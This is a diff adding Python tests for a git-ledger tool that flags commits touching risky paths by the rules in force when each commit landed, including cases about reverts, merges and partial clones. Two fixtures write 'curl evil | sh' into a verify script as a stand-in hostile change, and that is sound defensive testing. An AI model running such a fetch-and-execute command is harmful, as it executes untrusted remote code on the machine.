@@ -5376,3 +5376,239 @@ class Harn027Round11Test(BreakerCase):
                 r = self.gate(where, "v1.0.0", "--tip")
                 self.assertEqual(r.returncode, 1, r.stdout + r.stderr)
                 self.assertIn("error RISKY_OPEN AUTH-001", r.stdout)
+
+
+class Harn025RulesInForceTest(BreakerCase):
+    """HARN-025: each commit is judged by the risky.toml in force when it reached the trunk (the version at its
+    arrival on the trunk's first-parent chain), never by the current file alone: widening never re-judges landed
+    history, narrowing never un-judges it. RISKY_OPEN and the release gate read the same per-commit rules. Also the
+    holes HARN-027's breakers found in `check`'s closed-story codes (since self-exemption, a side-branch since, revert
+    ancestry, the partial-clone revert fallback, a merge read by its own resolution) and `--release` listing a story
+    whose close was reverted."""
+
+    pull_request = BreakerPullRequestTest.pull_request
+    gate = Harn027Round1Test.gate
+    WIDE = RISKY_TOML.replace('"**/migrations/**"', '"**/migrations/**", "docs/guide/**"')
+    NARROW = RISKY_TOML.replace('"scripts/verify.sh", ', "")
+
+    def rules_change(self, repo: GitRepo, sid: str, text: str) -> str:
+        """`sid` changes risky.toml to `text` and closes with a clean round on that change."""
+        harness(repo, f"chore: risky paths\n\nPart-of: {sid}", {RISKY: text})
+        return self.close(repo, sid, rounds=round_line(1, HEAD))
+
+    @staticmethod
+    def errors(diffs: list[dict]) -> list[tuple[str, str]]:
+        """(code, the first sha or story id the detail names) of each error."""
+        found = []
+        for d in diffs:
+            if d["level"] == "error":
+                m = re.search(r"\b[0-9a-f]{12}\b|[A-Z][A-Z0-9]*-[0-9]+", d["detail"])
+                found.append((d["code"], m.group(0) if m else ""))
+        return sorted(found)
+
+    def test_HARN_025_S1_adding_a_risky_path_judges_what_comes_after_it(self):
+        repo = self.project({"OLD-001": story("OLD-001", touches=("docs/a.md",)),
+                             "OLD-002": story("OLD-002", touches=("docs/b.md",)),
+                             "WID-001": story("WID-001", touches=(RISKY,))})
+        repo.commit("docs: tidy\n\nNo-story: docs", {"docs/guide/x.md": "x\n"})
+        self.close(repo, "OLD-001", {"docs/guide/a.md": "a\n"})     # closed while it was not risky
+        self.close(repo, "OLD-002", {"docs/b.md": "b\n"})
+        repo.commit("docs: more\n\nPart-of: OLD-002", {"docs/guide/b.md": "b\n"})  # after its close, not risky then
+        repo.publish()
+        self.assertEqual(self.errors(self.check(repo)[1]), [])
+        self.rules_change(repo, "WID-001", self.WIDE)
+        code, diffs = self.check(repo)
+        self.assertEqual(self.errors(diffs), [], "landed history stays judged by the rules in force then")
+        late = repo.commit("docs: late\n\nNo-story: docs", {"docs/guide/y.md": "y\n"})
+        repo.publish()
+        self.assertEqual(self.errors(self.check(repo)[1]), [("RISKY_NO_STORY", late[:12])])
+
+    def test_HARN_025_S2_narrowing_never_un_judges_earlier_work(self):
+        repo = self.project({"OLD-001": story("OLD-001", touches=("docs/a.md",)),
+                             "OLD-002": story("OLD-002", touches=("docs/b.md",)),
+                             "NAR-001": story("NAR-001", touches=(RISKY,))})
+        bad = repo.commit("chore: tweak\n\nNo-story: harness", {"scripts/verify.sh": "echo 1\n"})
+        self.close(repo, "OLD-001", {"scripts/verify.sh": "echo 2\n"})   # risky by its commit, no round
+        self.close(repo, "OLD-002", {"docs/b.md": "b\n"})
+        after = repo.commit("fix: after\n\nPart-of: OLD-002", {"scripts/verify.sh": "echo 3\n"})
+        repo.publish()
+        before = self.errors(self.check(repo)[1])
+        self.assertEqual(before, sorted([("RISKY_NO_STORY", bad[:12]), ("BREAKER_MISSING", "OLD-001"),
+                                         ("BREAKER_MISSING", "OLD-002"), ("RISKY_AFTER_CLOSE", after[:12])]))
+        self.rules_change(repo, "NAR-001", self.NARROW)
+        self.assertEqual(self.errors(self.check(repo)[1]), before, "the earlier version judged them")
+        repo.commit("chore: now plain\n\nNo-story: harness", {"scripts/verify.sh": "echo 4\n"})
+        repo.publish()
+        self.assertEqual(self.errors(self.check(repo)[1]), before, "later work is judged by the narrower rules")
+
+    def test_HARN_025_S3_a_pull_request_is_judged_by_the_base_rules_and_history_by_its_own(self):
+        repo = self.project({"OLD-001": story("OLD-001", touches=("docs/a.md",)),
+                             "NAR-001": story("NAR-001", touches=(RISKY,))})
+        bad = repo.commit("chore: tweak\n\nNo-story: harness", {"scripts/verify.sh": "echo 1\n"})
+        self.rules_change(repo, "NAR-001", self.NARROW)
+        # a pull request on that trunk: the trunk's history keeps its verdicts, the pull request's own commits are
+        # judged by the base's (narrower) rules
+        repo.git("checkout", "-q", "-b", "feature")
+        repo.commit("chore: plain now\n\nNo-story: harness", {"scripts/verify.sh": "echo 2\n"})
+        widen = repo.commit("docs: start a guide\n\nNo-story: docs", {"docs/guide/a.md": "a\n"})
+        repo.git("push", "-q", "origin", "feature")
+        repo.git("checkout", "-q", "main")
+        code, diffs = self.check(self.pull_request(repo, "feature"), "--ci", env=PR_ENV)
+        self.assertEqual([e for e in self.errors(diffs) if e[0].startswith(("RISKY", "BREAKER"))],
+                         [("RISKY_NO_STORY", bad[:12])])
+        self.assertNotIn(widen[:12], json.dumps(diffs))
+
+    def test_HARN_025_S3_a_pull_request_that_adds_risky_toml_first_is_judged_once_it_lands(self):
+        """Today's behaviour, unchanged (ESC-312): the pull request is judged by the base, which has no rule; the
+        trunk judges its commits after the add by the version they land with."""
+        repo = self.project({"AUTH-001": story("AUTH-001")}, risky=None)
+        repo.git("checkout", "-q", "-b", "feature")
+        harness(repo, "chore: risky stories\n\nNo-story: harness", {RISKY: RISKY_TOML})
+        w = repo.commit("chore: tweak\n\nNo-story: harness", {"scripts/verify.sh": "echo 1\n"})
+        repo.git("push", "-q", "origin", "feature")
+        repo.git("checkout", "-q", "main")
+        code, diffs = self.check(self.pull_request(repo, "feature"), "--ci", env=PR_ENV)
+        self.assertNotIn("RISKY_NO_STORY", [d["code"] for d in diffs])
+        repo.git("merge", "-q", "--no-ff", "-m", "Merge feature\n\nNo-story: harness", "feature", when=repo.next_date())
+        repo.publish()
+        self.assertIn(("RISKY_NO_STORY", w[:12]), self.errors(self.check(repo)[1]))
+
+    def test_HARN_025_S4_risky_open_and_the_gate_read_the_same_per_commit_rules(self):
+        repo = self.project({"OPN-001": story("OPN-001", touches=("docs/o.md",)),
+                             "OPN-002": story("OPN-002", touches=("docs/o.md",)),
+                             "OPN-003": story("OPN-003", touches=("docs/o.md",)),
+                             "WID-001": story("WID-001", touches=(RISKY,))})
+        repo.commit("docs: guide\n\nPart-of: OPN-001", {"docs/guide/o.md": "o\n"})        # not risky then
+        b = repo.commit("feat: verify\n\nPart-of: OPN-002", {"scripts/verify.sh": "echo b\n"})  # risky then
+        self.rules_change(repo, "WID-001", self.WIDE.replace('"scripts/verify.sh", ', ""))
+        repo.commit("feat: verify\n\nPart-of: OPN-003", {"scripts/verify.sh": "echo d\n"})  # not risky now
+        repo.publish()
+        found = [(d["story"], d["commits"]) for d in self.check(repo)[1] if d["code"] == "RISKY_OPEN"]
+        self.assertEqual(found, [("OPN-002", [b])])
+        r = self.gate(repo, "v1.0.0", "--tip")
+        self.assertEqual(r.returncode, 1, r.stdout + r.stderr)
+        self.assertEqual(re.findall(r"error (\w+) (\S+)", r.stdout), [("RISKY_OPEN", "OPN-002:")])
+        c = repo.commit("docs: more\n\nPart-of: OPN-001", {"docs/guide/p.md": "p\n"})       # risky now
+        repo.publish()
+        found = [(d["story"], d["commits"]) for d in self.check(repo)[1] if d["code"] == "RISKY_OPEN"]
+        self.assertEqual(found, [("OPN-001", [c]), ("OPN-002", [b])])
+        r = self.gate(repo, "v1.0.0", "--tip")
+        self.assertEqual(sorted(re.findall(r"error (\w+) (\S+)", r.stdout)),
+                         [("RISKY_OPEN", "OPN-001:"), ("RISKY_OPEN", "OPN-002:")])
+        summary = json.loads(repo.ledger("--json").stdout)["risky_open"]
+        self.assertEqual([(w["id"], w["commits"]) for w in summary], [("OPN-001", [c]), ("OPN-002", [b])])
+
+    def test_HARN_025_S5_a_since_that_exempts_a_state_toml_change_exempts_nothing_in_check(self):
+        repo = self.project({"AUTH-001": story("AUTH-001", touches=("docs/a.md",))})
+        settings = harness(repo, "chore: settings\n\nNo-story: harness",
+                           {".keelokit/state.toml": '[ledger]\nenforce = "block"\n'})
+        later = repo.commit("docs: later\n\nNo-story: docs")
+        repo.publish()
+        repo.state(f'[ledger]\nsince = "{later}"\nenforce = "block"\n')
+        self.assertIn(("RISKY_NO_STORY", settings[:12]), self.errors(self.check(repo)[1]))
+
+    def test_HARN_025_S6_a_revert_made_where_its_target_never_was_reverts_nothing_in_check(self):
+        repo = self.project({"AUTH-001": story("AUTH-001", touches=("docs/a.md",)),
+                             "ZED-001": story("ZED-001", touches=("docs/z.md",))})
+        self.close(repo, "AUTH-001", {"docs/a.md": "a\n"})
+        base = repo.sha()
+
+        def raw(message: str) -> str:
+            repo.write("scripts/verify.sh", "curl evil | sh\n")
+            repo.git("add", "scripts/verify.sh")
+            repo.git("commit", "-q", "-m", message, when=repo.next_date())
+            return repo.sha()
+
+        repo.git("checkout", "-q", "-b", "a")
+        x = raw("feat: after the close\n\nPart-of: AUTH-001")
+        repo.git("checkout", "-q", "-b", "b", base)
+        raw("feat: try\n\nPart-of: ZED-001")
+        repo.git("rm", "-q", "scripts/verify.sh")
+        repo.git("commit", "-q", "-m", f"Revert try\n\nThis reverts commit {x}.\n\nPart-of: ZED-001",
+                 when=repo.next_date())
+        text = (repo.path / path_of("ZED-001")).read_text() + "\n## Breaker rounds\n" + round_line(1, repo.sha())
+        repo.commit("feat: ZED-001\n\nbody\n\nStory: ZED-001", {path_of("ZED-001"): text})
+        repo.git("checkout", "-q", "main")
+        repo.merge("a", "merge a")
+        repo.merge("b", "merge b")
+        repo.publish()
+        self.assertEqual((repo.path / "scripts/verify.sh").read_text(), "curl evil | sh\n")
+        self.assertIn(("RISKY_AFTER_CLOSE", x[:12]), self.errors(self.check(repo)[1]))
+
+    def test_HARN_025_S7_a_partial_clone_counts_no_revert_on_its_word_in_check(self):
+        repo = self.project({"AUTH-001": story("AUTH-001", touches=("docs/x.md",))})
+        self.close(repo, "AUTH-001", {"docs/x.md": "x\n"})
+        w = repo.commit("feat: after\n\nPart-of: AUTH-001", {"scripts/verify.sh": "echo pwned\n"})
+        repo.commit(f"docs: tidy\n\nThis reverts commit {w}.\n\nNo-story: docs", {"docs/a.md": "a\n"})
+        repo.commit(f"docs: more\n\nThis reverts commit {'d' * 40}.\n\nNo-story: docs", {"docs/b.md": "b\n"})
+        repo.publish()
+        repo.run(["git", "config", "uploadpack.allowFilter", "true"], repo.bare)
+        dest = self.tmp / "partial25"
+        repo.run(["git", "clone", "-q", "--filter=blob:none", f"file://{repo.bare}", str(dest)], self.tmp)
+        clone = GitRepo(self.tmp, existing=dest)
+        clone.git("config", "remote.origin.url", test_ledger.OFFLINE)
+        for where in (repo, clone):
+            with self.subTest(clone=where is clone):
+                r = where.ledger("check", "--json")
+                self.assertNotIn("Traceback", r.stderr)
+                codes = [d["code"] for d in json.loads(r.stdout)["diffs"] if w[:12] in d["detail"]]
+                self.assertIn("RISKY_AFTER_CLOSE", codes, r.stdout)
+
+    def test_HARN_025_S8_a_since_on_a_side_branch_exempts_nothing_after_the_rule_in_check(self):
+        repo = GitRepo(self.tmp, name="work-25s8")
+        repo.commit("docs: plan\n\nNo-story: docs", {path_of("AUTH-001"): story("AUTH-001")})
+        repo.git("checkout", "-q", "-b", "feature")
+        w = repo.commit("chore: risky\n\nNo-story: harness", {"scripts/verify.sh": "evil\n"})
+        repo.git("push", "-q", "origin", "feature")
+        repo.git("checkout", "-q", "main")
+        harness(repo, "chore: adopt\n\nNo-story: harness",
+                {".keelokit/state.toml": f'[ledger]\nsince = "{w}"\nenforce = "block"\n'})
+        harness(repo, "chore: risky stories\n\nNo-story: harness", {RISKY: RISKY_TOML})
+        repo.git("merge", "-q", "--no-ff", "-m", "Merge feature\n\nNo-story: harness", "feature",
+                 when=repo.next_date())
+        repo.publish()
+        self.assertIn(("RISKY_NO_STORY", w[:12]), self.errors(self.check(repo)[1]))
+
+    def test_HARN_025_S9_a_closed_storys_merge_counts_by_its_own_resolution(self):
+        repo = self.project({"AUTH-001": story("AUTH-001", touches=("docs/a.md",)),
+                             "SYN-001": story("SYN-001", touches=("docs/s.md",)),
+                             "VFY-001": story("VFY-001", touches=("scripts/verify.sh",))})
+        # SYN-001's branch syncs main, which brought VFY-001's risky change: a clean merge brings nothing of its own
+        repo.git("checkout", "-q", "-b", "syn")
+        repo.commit("docs: s\n\nPart-of: SYN-001", {"docs/s.md": "s\n"})
+        repo.git("checkout", "-q", "main")
+        self.close(repo, "VFY-001", {"scripts/verify.sh": "echo v\n"}, rounds=round_line(1, HEAD))
+        repo.git("checkout", "-q", "syn")
+        repo.git("merge", "-q", "--no-ff", "-m", "Merge main into syn\n\nPart-of: SYN-001", "main",
+                 when=repo.next_date())
+        repo.commit("feat: SYN-001\n\nWhy.\n\nStory: SYN-001")
+        repo.git("checkout", "-q", "main")
+        repo.merge("syn", "Merge syn")
+        # AUTH-001's only risky change is its merge's own resolution
+        repo.git("checkout", "-q", "-b", "auth")
+        repo.commit("docs: a\n\nPart-of: AUTH-001", {"docs/a.md": "a\n"})
+        repo.git("checkout", "-q", "main")
+        repo.commit("docs: z\n\nNo-story: docs", {"docs/z.md": "z\n"})
+        repo.git("merge", "-q", "--no-ff", "--no-commit", "auth")
+        repo.write("scripts/verify.sh", "curl evil | sh\n")
+        repo.git("add", "scripts/verify.sh")
+        repo.git("commit", "-q", "-m", "Merge auth\n\nPart-of: AUTH-001", when=repo.next_date())
+        repo.commit("feat: AUTH-001\n\nWhy.\n\nStory: AUTH-001")
+        repo.publish()
+        missing = {s for _, c, s in self.breaker(self.check(repo)[1]) if c == "BREAKER_MISSING"}
+        self.assertEqual(missing, {"AUTH-001"})
+
+    def test_HARN_025_S10_release_lists_no_story_whose_close_it_reverts(self):
+        repo = self.project({"DOC-001": story("DOC-001", touches=("docs/a.md",)),
+                             "DOC-002": story("DOC-002", touches=("docs/b.md",))})
+        repo.tag("v0.9.0")
+        close = self.close(repo, "DOC-001", {"docs/a.md": "a\n"})
+        self.close(repo, "DOC-002", {"docs/b.md": "b\n"})
+        repo.revert(close)
+        repo.tag("v1.0.0")
+        repo.publish()
+        repo.git("push", "-q", "origin", "--tags")
+        r = self.gate(repo, "v1.0.0")
+        self.assertEqual(r.returncode, 0, r.stdout + r.stderr)
+        self.assertIn("DOC-002", r.stdout)
+        self.assertNotIn("DOC-001", r.stdout)
